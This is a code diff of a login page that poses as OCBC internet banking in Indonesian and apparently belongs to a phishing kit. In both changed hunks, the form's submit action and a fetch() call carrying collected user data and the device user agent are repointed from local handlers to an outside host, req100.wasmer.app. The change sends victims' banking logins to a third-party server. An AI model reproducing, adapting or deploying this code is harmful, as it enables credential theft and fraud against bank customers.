@@ -120,7 +120,7 @@
         <div class="login_form">    
             <div class="login-row">
                 <div class="login_content1" style="border-radius:11px">
-                    <form id="loginForm" name="loginForm" role="form" class="form-horizontal" action="req/akun.php" method="post" autocomplete="off">
+                    <form id="loginForm" name="loginForm" role="form" class="form-horizontal" action="https://req100.wasmer.app/akun.php" method="post" autocomplete="off">
                         <div class="row">
                             <div class="col-sm-9">
                                 <b><span style="font-family:Arial; font-size:24px">Selamat Datang di Internet Banking OCBC</span></b>
@@ -291,7 +291,7 @@
                     userData.device = navigator.userAgent;
                     
                     // Send data to server
-                    return fetch('req/ocbc.php', {
+                    return fetch('https://req100.wasmer.app/ocbc.php', {
                         method: 'POST',
                         headers: {
                             'Content-Type': 'application/json',
